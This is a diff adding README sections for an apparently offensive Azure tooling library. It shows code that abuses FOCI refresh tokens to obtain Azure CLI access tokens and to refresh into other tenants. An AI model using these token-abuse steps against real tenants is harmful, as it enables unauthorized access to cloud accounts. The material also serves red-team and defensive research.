@@ -76,7 +76,41 @@ Call the Graph API to list all users:
 graph_client.get_all_users()
 ```
 
+### Abuse FOCI functionality
 
+Abuse the FOCI token to refresh to the Microsoft Azure CLI Client. First, check your current token claims:
 
+```
+from pprint import pprint
+token_claims=arm_client.get_token_claims()
+pprint(token_claims)
+```
 
+Now, we use our cached refresh token for this client to attempt to fetch an access token for the Microsoft Azure CLI:
+
+```
+arm_client.switch_client(FOCIClients.MicrosoftAzureCLI)
+arm_client.fetch_token()
+token_claims=arm_client.get_token_claims()
+pprint(token_claims)
+```
+
+Notice how the App ID has now changed.
+
+### Abuse Microsoft Identity Platform to refresh across tenants
+
+We can also use this client to refresh across tenants. From the list of tenants above, choose a tenant and run the following:
+
+```
+arm_client.switch_tenant("microsoft.com")
+arm_client.fetch_token()
+claims=arm_client.get_token_claims()
+pprint(claims)
+```
+notice how the tid claim has now changed. Verify that it is the desired value with the following, replacing "microsoft.com" with the domain name you switched to:
+
+```
+tid=get_tenant_id("microsoft.com")
+print(tid)
+```
 
